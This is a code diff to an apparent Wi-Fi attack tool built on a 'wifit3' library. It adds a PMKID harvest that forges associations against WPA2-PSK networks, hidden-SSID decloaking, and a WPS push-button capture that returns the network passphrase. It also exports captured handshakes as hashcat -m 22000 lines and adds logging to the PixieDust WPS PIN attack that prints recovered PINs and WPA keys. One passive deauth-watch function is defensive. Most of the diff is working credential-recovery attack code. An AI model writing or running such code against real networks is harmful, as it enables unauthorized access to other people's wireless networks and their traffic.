@@ -42,6 +42,14 @@ class AccessPoint:
     model: str = ""
     wps: bool = True
     clients: int = 0          # unique client MACs seen in data frames during the scan
+    # RSN posture, straight from the beacon's RSN element. Needed by the audit
+    # screen to explain WPA3/SAE and 802.11w (PMF) without re-parsing frames.
+    wpa3: bool = False
+    transition: bool = False
+    pmf_capable: bool = False
+    pmf_required: bool = False
+    # True while the AP advertises an active WPS Push-Button window.
+    pbc_active: bool = False
 
     @property
     def wsc_2_0(self) -> bool:
@@ -60,6 +68,11 @@ class AccessPoint:
             "vendor": self.vendor,
             "model": self.model,
             "clients": self.clients,
+            "wpa3": self.wpa3,
+            "transition": self.transition,
+            "pmf_capable": self.pmf_capable,
+            "pmf_required": self.pmf_required,
+            "pbc_active": self.pbc_active,
         }
 
 
@@ -176,6 +189,8 @@ class HandshakeCapture:
 
     ap: AccessPoint
     path: str = ""
+    # The same handshake as a hashcat ``-m 22000`` line, written next to the pcap.
+    hc22000_path: str = ""
     frames: int = 0
     eapol_frames: int = 0
     messages: list = field(default_factory=list)
@@ -197,6 +212,7 @@ class HandshakeCapture:
     def to_dict(self) -> dict:
         return {
             "path": self.path,
+            "hc22000_path": self.hc22000_path,
             "frames": self.frames,
             "eapol_frames": self.eapol_frames,
             "messages": list(self.messages),
@@ -244,6 +260,9 @@ class Session:
     def __init__(self, iface):
         self.iface = iface
         self.last_scan_stats: dict = {}
+        # wifit3's campaign framework drives a WlanArray, not a bare interface.
+        # Created lazily so WPS capture/verify never pay for it.
+        self.array = None
 
     # -- info -------------------------------------------------------------
 
@@ -400,6 +419,286 @@ class Session:
         """Associate and capture the WPS M1 -> M3 exchange (no M4)."""
         return await _capture_m3(self.iface, ap, timeout, ui)
 
+    # -- PMKID harvest ----------------------------------------------------
+
+    def _ensure_array(self):
+        """The wifit3 radio pool the campaign framework needs, built on first use.
+
+        ``attach()`` registers one more RX callback on the interface, so the
+        array keeps its own registry of APs (with the parsed RSN/AKM/PMF
+        element) while the normal scan/capture callbacks keep working.
+        """
+        if self.array is None:
+            from wifit3.wlan.array import WlanArray
+            array = WlanArray()
+            array.attach(self.iface)
+            self.array = array
+        return self.array
+
+    @staticmethod
+    def _array_ap(array, bssid: str):
+        """The array's AP model for *bssid* (keys and beacons are lower-case)."""
+        key = (bssid or "").lower()
+        found = getattr(array, "access_points", None) or {}
+        ap = found.get(key)
+        if ap is None:
+            for candidate in found.values():
+                if (getattr(candidate, "bssid", "") or "").lower() == key:
+                    ap = candidate
+                    break
+        return ap
+
+    async def _pmkid_target(self, ap: AccessPoint, ui=None, listen: float = 3.0):
+        """The wifit3 AP parsed from this BSSID's own beacon.
+
+        A scan result only carries the label the scan kept; the campaign needs
+        the full RSN element (AKM suites, RSN IE, PMF posture). When the array
+        has not heard the BSSID yet, listen on its channel briefly so a beacon
+        fills the registry in.
+        """
+        array = self._ensure_array()
+        target = self._array_ap(array, ap.bssid)
+        if target is not None and getattr(target, "akm_suites", None):
+            return target
+        try:
+            await self.iface.set_channel(ap.channel, scan=True)
+        except Exception:
+            pass
+        deadline = time.monotonic() + max(1.0, listen)
+        while time.monotonic() < deadline:
+            await asyncio.sleep(0.2)
+            target = self._array_ap(array, ap.bssid)
+            if target is not None and getattr(target, "akm_suites", None):
+                break
+        return target
+
+    async def pmkid_harvest(self, ap: AccessPoint, timeout: float = 60.0,
+                            ui=None) -> dict:
+        """Harvest the PMKID of one WPA2-PSK network.
+
+        Runs wifit3's ``PmkidHarvestAttack`` campaign: forge an association
+        whose RSN IE forces AKM=PSK, read the PMKID carried in the AP's first
+        EAPOL message, then leave. The campaign object owns the radio mutex and
+        its own teardown, so ``_drive()`` is what must be awaited.
+        """
+        from wifit3.campaigns.pmkid import PmkidHarvestAttack
+
+        started = time.monotonic()
+
+        def fail(message: str) -> dict:
+            if ui:
+                ui.warn(message)
+            return {
+                "ok": False,
+                "harvested": False,
+                "pmkid": "",
+                "client_mac": "",
+                "elapsed_s": round(time.monotonic() - started, 3),
+                "attempts": 0,
+                "error": message,
+            }
+
+        if not ap.bssid:
+            return fail("no BSSID: run a scan first")
+        if not 1 <= int(ap.channel or 0) <= 14:
+            return fail(f"{ap.bssid}: invalid channel {ap.channel}")
+        if not (ap.ssid or "").strip():
+            return fail(f"{ap.bssid}: hidden SSID, cannot associate")
+
+        target = await self._pmkid_target(ap, ui=ui)
+        if target is None:
+            return fail(f"{ap.bssid}: not heard on the air; rescan and retry")
+
+        reason = PmkidHarvestAttack.ineligible_reason(target)
+        if not PmkidHarvestAttack.visible(target) or reason:
+            return fail(f"{ap.bssid}: {reason or 'not PMKID-eligible'}")
+
+        if ui:
+            ui.info(f"PMKID harvest: {target.bssid} on channel {target.channel}")
+
+        attack = PmkidHarvestAttack(
+            self.array, target, log=(ui.info if ui else None))
+        if not attack.run():
+            return fail("radio busy: another capture or attack is running")
+
+        task = attack._task
+        done, _ = await asyncio.wait({task}, timeout=max(5.0, float(timeout)))
+        if not done:
+            # Cooperative stop first: _loop() checks ``stopped`` each pass and
+            # _drive() runs teardown() in its finally block.
+            attack.stopped = True
+            try:
+                await asyncio.wait_for(asyncio.shield(task), timeout=10.0)
+            except Exception:
+                task.cancel()
+                try:
+                    await task
+                except BaseException:
+                    pass
+
+        pmkid = attack.pmkid
+        elapsed = round(time.monotonic() - started, 3)
+        if pmkid:
+            if ui:
+                ui.ok(f"PMKID harvested: {pmkid.hex()}")
+            return {
+                "ok": True,
+                "harvested": True,
+                "pmkid": pmkid.hex(),
+                "client_mac": attack.client_mac,
+                "elapsed_s": elapsed,
+                "attempts": attack.attempts,
+                "error": "",
+            }
+        reason_text = attack.fail_reason.value if attack.fail_reason else "no_response"
+        return fail(f"PMKID harvest failed: {reason_text}")
+
+    # -- WPS lab: M1 probe, hidden-SSID decloak, Push-Button capture ------
+
+    async def wps_probe(self, ap: AccessPoint, ui=None) -> dict:
+        """One active WPS M1 probe: does this AP answer a WPS association at all?"""
+        from wifit3.campaigns.probe import probe_ap
+
+        target = await self._pmkid_target(ap, ui=ui, listen=2.5)
+        if target is None:
+            return {"ok": False, "detail": f"{ap.bssid}: not heard on the air; rescan",
+                    "vendor": "", "model": ""}
+        try:
+            result = await probe_ap(self.iface, target)
+        except Exception as exc:
+            return {"ok": False, "detail": str(exc), "vendor": "", "model": ""}
+        return {
+            "ok": bool(result.ok),
+            "detail": result.detail or "",
+            "vendor": result.vendor or "",
+            "model": result.model or "",
+        }
+
+    async def decloak(self, ap: AccessPoint, timeout: float = 45.0, ui=None) -> dict:
+        """Guess a hidden AP's SSID with wifit3's DecloakCampaign."""
+        from wifit3.campaigns.decloak import DecloakCampaign
+
+        target = await self._pmkid_target(ap, ui=ui, listen=2.5)
+        if target is None:
+            return {"ok": False, "ssid": "", "detail": f"{ap.bssid}: not heard on the air",
+                    "sent": 0, "planned": 0}
+        attack = DecloakCampaign(self.array, target, log=(ui.info if ui else None))
+        if not attack.run():
+            return {"ok": False, "ssid": "", "detail": "radio busy",
+                    "sent": 0, "planned": 0}
+        task = attack._task
+        done, _ = await asyncio.wait({task}, timeout=max(10.0, float(timeout)))
+        if not done:
+            attack.stopped = True
+            try:
+                await asyncio.wait_for(asyncio.shield(task), timeout=8.0)
+            except Exception:
+                task.cancel()
+                try:
+                    await task
+                except BaseException:
+                    pass
+        return {
+            "ok": attack.revealed is not None,
+            "ssid": attack.revealed or "",
+            "detail": "" if attack.revealed else "no candidate matched",
+            "sent": int(getattr(attack, "sent", 0) or 0),
+            "planned": int(getattr(attack, "planned", 0) or 0),
+        }
+
+    async def pbc_capture(self, ap: AccessPoint, timeout: float = 60.0, ui=None) -> dict:
+        """Opportunistic WPS Push-Button: associate during the AP's PBC window."""
+        from wifit3.campaigns.pbc import WpsPbcCampaign
+
+        target = await self._pmkid_target(ap, ui=ui, listen=2.5)
+        if target is None:
+            return {"ok": False, "psk": "", "detail": f"{ap.bssid}: not heard on the air",
+                    "status": ""}
+        attack = WpsPbcCampaign(self.array, target, log=(ui.info if ui else None))
+        if not attack.run():
+            return {"ok": False, "psk": "", "detail": "radio busy", "status": ""}
+        task = attack._task
+        done, _ = await asyncio.wait({task}, timeout=max(10.0, float(timeout)))
+        if not done:
+            attack.stopped = True
+            try:
+                await asyncio.wait_for(asyncio.shield(task), timeout=8.0)
+            except Exception:
+                task.cancel()
+                try:
+                    await task
+                except BaseException:
+                    pass
+        outcome = attack.outcome
+        psk = (outcome.psk or "") if outcome is not None else ""
+        status = ""
+        if outcome is not None:
+            status = str(getattr(outcome, "result", "") or "")
+        return {
+            "ok": bool(psk),
+            "psk": psk,
+            "detail": (outcome.detail or "") if outcome is not None else "no outcome",
+            "status": status,
+        }
+
+    async def deauth_watch(self, ap: AccessPoint, timeout: float = 20.0,
+                           ui=None) -> dict:
+        """Passive 802.11 deauth/disassoc counter for one AP's channel.
+
+        Read-only: no frame is transmitted. Counts the reason codes heard while
+        the radio sits on the AP's channel, so a burst can be noticed without
+        capturing a handshake first.
+        """
+        from wifit3.dot11.deauth import reason_description
+        from wifit3.dot11.packet import DeauthPacket
+
+        if not ap.bssid:
+            return {"ok": False, "total": 0, "reasons": [], "error": "no BSSID"}
+        if not 1 <= int(ap.channel or 0) <= 14:
+            return {"ok": False, "total": 0, "reasons": [],
+                    "error": f"invalid channel {ap.channel}"}
+
+        target = ap.bssid.lower()
+        counts: dict[str, int] = {}
+        total = 0
+
+        def on_packet(pkt):
+            nonlocal total
+            if not isinstance(pkt, DeauthPacket):
+                return
+            frame_bssid = (getattr(pkt, "bssid", "") or "").lower()
+            if frame_bssid and frame_bssid != target:
+                return
+            total += 1
+            label = reason_description(getattr(pkt, "reason", None))
+            counts[label] = counts.get(label, 0) + 1
+
+        if ui:
+            ui.info(
+                f"passive deauth watch on channel {ap.channel} for "
+                f"{max(5.0, float(timeout)):.0f}s (no TX)"
+            )
+        await self.iface.set_channel(int(ap.channel), scan=True)
+        self.iface.register_rx_callback(on_packet)
+        try:
+            deadline = time.monotonic() + max(5.0, float(timeout))
+            while time.monotonic() < deadline:
+                if getattr(self.iface, "_device_lost", False):
+                    raise util.PixieError(
+                        "USB adapter disconnected during the watch (detached)")
+                await asyncio.sleep(0.5)
+        finally:
+            self.iface.unregister_rx_callback(on_packet)
+
+        reasons = [f"{name} × {count}"
+                   for name, count in sorted(counts.items(), key=lambda kv: -kv[1])]
+        if ui:
+            if total:
+                ui.warn(f"{total} deauth/disassoc frame(s) heard")
+            else:
+                ui.ok("no deauth/disassoc frame heard")
+        return {"ok": True, "total": total, "reasons": reasons, "error": ""}
+
     # -- WPA 4-way handshake capture (monitor RX + optional bounded deauth) --
 
     async def capture_handshake(self, ap: AccessPoint, timeout: float = 120.0,
@@ -427,6 +726,7 @@ class Session:
         is counted and reported, so this can never turn into a deauth flood.
         """
         from wifit3.crack.handshake import crackable_pairs
+        from wifit3.crack.hc22000_format import eapol_hashlines
         from wifit3.dot11.packet import BeaconPacket, EapolPacket
         from wifit3.models.handshake import Handshake, HandshakeMessage
         from wifit3.persist.pcap import write_pcap
@@ -710,6 +1010,7 @@ class Session:
         # A pcap is written only for a real, crackable pair.  Nothing else is
         # ever left on disk, so "stop capture" cannot produce an invalid file.
         path = ""
+        hc22000_path = ""
         if complete and records:
             if not folder:
                 notes.append("valid handshake found but no writable folder was given")
@@ -734,6 +1035,27 @@ class Session:
                             f"{written} frame(s) written · valid pair {pair_label} "
                             f"({valid_pairs} pair(s), client {first_client})"
                         )
+                        # The same handshake as hashcat accepts directly
+                        # (``hashcat -m 22000``), one WPA*02 line per pair.
+                        # Kept in its own try: a hash-building problem must never
+                        # discard the pcap that is already on disk.
+                        try:
+                            lines: list = []
+                            for _mac, hs, _pairs in valid_entries:
+                                for line in eapol_hashlines(ap.ssid or "", hs):
+                                    if line not in lines:
+                                        lines.append(line)
+                            if lines:
+                                hc_name = name[:-len(".pcap")] + ".hc22000"
+                                hc_path = os.path.join(folder, hc_name)
+                                with open(hc_path, "w", encoding="utf-8") as fh:
+                                    fh.write("\n".join(lines) + "\n")
+                                hc22000_path = hc_path
+                                notes.append(f"{len(lines)} hc22000 line(s) written")
+                        except Exception as exc:
+                            notes.append(f"hc22000 write failed: {exc}")
+                            if ui:
+                                ui.warn(f"could not write the hc22000 file: {exc}")
                 except Exception as exc:
                     notes.append(f"pcap write failed: {exc}")
                     path = ""
@@ -759,6 +1081,8 @@ class Session:
             )
             if path:
                 ui.ok(f"valid handshake ({pair_label}) saved to {path}")
+            if hc22000_path:
+                ui.ok(f"hashcat -m 22000 file saved to {hc22000_path}")
             elif complete:
                 ui.warn("a crackable handshake was found but no file could be written")
             elif end_reason == "cancelled":
@@ -770,6 +1094,7 @@ class Session:
         return HandshakeCapture(
             ap=ap,
             path=path,
+            hc22000_path=hc22000_path,
             frames=frames,
             eapol_frames=eapol_frames,
             messages=sorted(messages),
@@ -932,6 +1257,15 @@ def _record_beacon(found: dict, pkt, include_all: bool = False, fallback_channel
     )
     vendor = wsc_vendor or _vendor_for(bssid)
     model = wsc_model
+    wpa3 = bool(getattr(pkt, "wpa3", False))
+    transition = bool(getattr(pkt, "transition_mode", False))
+    pmf_capable = bool(getattr(pkt, "pmf_capable", False))
+    pmf_required = bool(getattr(pkt, "pmf_required", False))
+    pbc_active = bool(
+        wps
+        and getattr(pkt, "wps_selected_registrar", False)
+        and getattr(pkt, "wps_device_password_id", None) == 0x0004
+    )
 
     current = found.get(bssid)
     if current is not None:
@@ -942,6 +1276,13 @@ def _record_beacon(found: dict, pkt, include_all: bool = False, fallback_channel
             current.channel = channel
         if (not current.encryption or current.encryption == "OPEN") and encryption != "OPEN":
             current.encryption = encryption
+        # RSN flags are monotonic: one beacon carrying them is enough, and a
+        # later malformed frame must not erase what we already decoded.
+        current.wpa3 = current.wpa3 or wpa3
+        current.transition = current.transition or transition
+        current.pmf_capable = current.pmf_capable or pmf_capable
+        current.pmf_required = current.pmf_required or pmf_required
+        current.pbc_active = current.pbc_active or pbc_active
         # WSC names are more specific than the OUI fallback, so a later beacon
         # always upgrades it; a blank reading never erases a known value.
         if wsc_vendor and current.vendor != wsc_vendor:
@@ -966,6 +1307,11 @@ def _record_beacon(found: dict, pkt, include_all: bool = False, fallback_channel
         vendor=vendor,
         model=model,
         wps=wps,
+        wpa3=wpa3,
+        transition=transition,
+        pmf_capable=pmf_capable,
+        pmf_required=pmf_required,
+        pbc_active=pbc_active,
     )
 
 
@@ -992,6 +1338,7 @@ async def _capture_m3(iface, ap: AccessPoint, timeout: float, ui) -> Capture:
     from wifit3.dot11.wsc import crypto as wc
     from wifit3.dot11.wsc import messages as M
     from wifit3.dot11.wsc.assoc_ie import WPS_REQ_REGISTRAR, wps_assoc_ie
+    from wifit3.campaigns.wps.registrar import _short_hex
 
     if not ap.bssid:
         raise util.PixieError("no BSSID: run 'pixie live scan' first")
@@ -1029,14 +1376,15 @@ async def _capture_m3(iface, ap: AccessPoint, timeout: float, ui) -> Capture:
     transport.start()
     try:
         if ui:
-            ui.info(f"associating with {ap.bssid} ({ap.ssid!r}, ch {ap.channel}) ...")
+            ui.info(f"Associating with AP {ap.bssid} ({ap.ssid}, ch {ap.channel})…")
         if not await assoc.associate():
             raise util.PixieError(
                 f"{ap.bssid}: association refused - {assoc.fail_reason or 'no answer'}\n"
                 "  check the channel/SSID, and that the AP is not blocking new clients"
             )
         if ui:
-            ui.info("association ok - waiting for WPS M1 ...")
+            ui.ok(f"Associated with {ap.bssid} (ESSID: {ap.ssid})")
+            ui.info("Waiting for WPS M1…")
         await _exchange_m1_m3(transport, ap, bssid, our_mac, wsc_20, timeout,
                               capture, ui)
         return capture
@@ -1069,12 +1417,15 @@ async def _exchange_m1_m3(transport, ap: AccessPoint, bssid: bytes, our_mac: byt
 
     start = _data_frame(M, bssid, our_mac, M.eapol_start())
     await transport.send_no_wait(start)
+    if ui:
+        ui.info("Sending EAPOL Start…")
 
     deadline = time.monotonic() + timeout
     window = 8.0
     pke = nonce_e = mac_e = authkey = None
     m2_attrs = last_frame = None
     saw_m1 = False
+    saw_identity = False
     while time.monotonic() < deadline:
         remaining = deadline - time.monotonic()
         frame = await transport.recv(min(window, max(0.1, remaining)))
@@ -1089,8 +1440,14 @@ async def _exchange_m1_m3(transport, ap: AccessPoint, bssid: bytes, our_mac: byt
             continue
 
         if parsed.is_identity_request:
+            first_identity = not saw_identity
+            saw_identity = True
+            if ui and first_identity:
+                ui.info("Received Identity Request")
             await transport.send_no_wait(_data_frame(
                 M, bssid, our_mac, M.eap_identity_response(parsed.eap_id)))
+            if ui and first_identity:
+                ui.info("Sending Identity Response…")
             continue
 
         if parsed.is_eap_failure or parsed.wsc_msg_type == M.WPS_WSC_NACK:
@@ -1122,7 +1479,9 @@ async def _exchange_m1_m3(transport, ap: AccessPoint, bssid: bytes, our_mac: byt
             if not saw_m1:
                 saw_m1 = True
                 if ui:
-                    ui.info(f"M1 received ({len(pke)}B PKe) - sent M2, waiting for M3")
+                    ui.info("Received WPS Message M1")
+                    getattr(ui, "param", ui.info)(f"E-Nonce: {_short_hex(nonce_e)}")
+                    ui.info("Sending WPS Message M2…")
             continue
 
         if msg_type == M.WPS_M3:
@@ -1164,7 +1523,10 @@ async def _exchange_m1_m3(transport, ap: AccessPoint, bssid: bytes, our_mac: byt
             except Exception:
                 pass
             if ui:
-                ui.ok("M3 received - PixieDust values captured (M4 not sent)")
+                ui.info("Received WPS Message M3")
+                getattr(ui, "param", ui.info)(f"E-Hash1: {_short_hex(e_hash1)}")
+                getattr(ui, "param", ui.info)(f"E-Hash2: {_short_hex(e_hash2)}")
+                ui.ok("PixieDust values captured")
             return
 
         # M5/M7 are for a full PIN attempt (verify), stale retransmits are ignored.
@@ -1283,6 +1645,34 @@ async def _cleanup_wlan_session(iface, transport, assoc, bssid: bytes, our_mac: 
         pass
 
 
+def _wps_log(ui):
+    """Route the registrar's tagged lines to the matching UI level.
+
+    The registrar writes console-style lines ({@code [*]}, {@code [+]},
+    {@code [-]}, {@code [!]}, {@code [P]}); the bridge turns those tags into
+    coloured terminal lines instead of treating everything as INFO.
+    """
+    if ui is None:
+        return None
+
+    def _log(msg: str) -> None:
+        text = msg or ""
+        if text.startswith("[+] "):
+            ui.ok(text[4:])
+        elif text.startswith("[-] "):
+            getattr(ui, "error", ui.bad)(text[4:])
+        elif text.startswith("[!] "):
+            ui.warn(text[4:])
+        elif text.startswith("[P] "):
+            getattr(ui, "param", ui.info)(text[4:])
+        else:
+            if text.startswith("[*] "):
+                text = text[4:]
+            ui.info(text)
+
+    return _log
+
+
 async def _auto_pin_to_psk(
     iface,
     ap: AccessPoint,
@@ -1313,20 +1703,28 @@ async def _auto_pin_to_psk(
     if not ap.ssid:
         raise util.PixieError(f"{ap.bssid}: hidden SSID, cannot associate")
 
+    if ui:
+        ui.info("Running PixieDust…")
+        ui.info(f"Target: {ap.ssid} ({ap.bssid})  ch {ap.channel}")
+
     resolved_modes = list(modes) if modes else wpscrack.resolve_modes(None, deep=deep)
     bssid = str_to_mac(ap.bssid)
-    wps_log = (lambda msg: ui.info(msg)) if ui else None
+    wps_log = _wps_log(ui)
     notes: list[str] = []
 
     if not auto_verify:
         cap = await _capture_m3(iface, ap, capture_timeout, ui)
         if ui:
+            ui.info("Running Pixiewps…")
             ui.info("[STAGE] OFFLINE_SEARCH")
         crack_out = await asyncio.to_thread(
             wpscrack.crack, cap.values(), engine=engine, modes=resolved_modes, ui=ui,
         )
         crack_dict = crack_out.to_dict()
         pin = crack_out.pin
+        if ui and pin:
+            ui.ok(f"WPS pin: {pin}")
+            ui.info(f"Time taken: {crack_out.seconds:.2f}s")
         status = "verify_declined" if pin else "pin_not_found_in_session"
         verify = VerifyResult(
             attempted=False,
@@ -1379,7 +1777,7 @@ async def _auto_pin_to_psk(
 
     try:
         if ui:
-            ui.info(f"associating with {ap.bssid} ({ap.ssid!r}, ch {ap.channel}) ...")
+            ui.info(f"Associating with AP {ap.bssid} ({ap.ssid}, ch {ap.channel})…")
         if not await assoc.associate():
             reason = f"{ap.bssid}: association refused - {assoc.fail_reason or 'no answer'}"
             verify = VerifyResult(
@@ -1404,7 +1802,8 @@ async def _auto_pin_to_psk(
             )
 
         if ui:
-            ui.info("association ok - waiting for WPS M1 ...")
+            ui.ok(f"Associated with {ap.bssid} (ESSID: {ap.ssid})")
+            ui.info("Waiting for WPS M1…")
 
         registrar = WpsRegistrar(
             transport,
@@ -1433,7 +1832,8 @@ async def _auto_pin_to_psk(
             )
             captured_state["capture"] = cap
             if ui:
-                ui.ok("M3 received - PixieDust values captured")
+                ui.ok("PixieDust values captured")
+                ui.info("Running Pixiewps…")
                 ui.info("[STAGE] OFFLINE_SEARCH")
             crack_out = await asyncio.to_thread(
                 wpscrack.crack,
@@ -1445,10 +1845,9 @@ async def _auto_pin_to_psk(
             captured_state["crack"] = crack_out
             if crack_out.pin:
                 if ui:
-                    ui.ok(
-                        f"PIN recovered in {crack_out.seconds:.3f}s (mode: {crack_out.mode}) "
-                        f"-> continuing same WSC session (M4)"
-                    )
+                    ui.ok(f"WPS pin: {crack_out.pin}")
+                    ui.info(f"Time taken: {crack_out.seconds:.2f}s")
+                    ui.info(f"Trying PIN '{crack_out.pin}'…")
                     ui.info("[STAGE] VERIFY_PIN")
                 return crack_out.pin
             return None
@@ -1585,6 +1984,10 @@ async def _auto_pin_to_psk(
             verify_res.detail = "The router didn't start a new WPS session. Wait about a minute, then try again."
 
     if verify_res.ok and ui:
+        ui.ok(f"WPS PIN: {verify_res.pin}")
+        if verify_res.psk:
+            ui.ok(f"WPA PSK: {verify_res.psk}")
+        ui.ok(f"AP SSID: {verify_res.ssid or ap.ssid}")
         ui.info("[STAGE] PASSWORD")
 
     return AutoAttackResult(
@@ -1625,7 +2028,7 @@ async def _verify_pin(iface, ap: AccessPoint, pin: str, timeout: float, ui) -> V
     transport = WlanTransport(iface, bssid, our_mac)
     assoc.start()
     transport.start()
-    wps_log = (lambda msg: ui.info(msg)) if ui else None
+    wps_log = _wps_log(ui)
     try:
         if ui:
             ui.warn("verifying the PIN sends ONE real WPS attempt (M4 -> M7)")
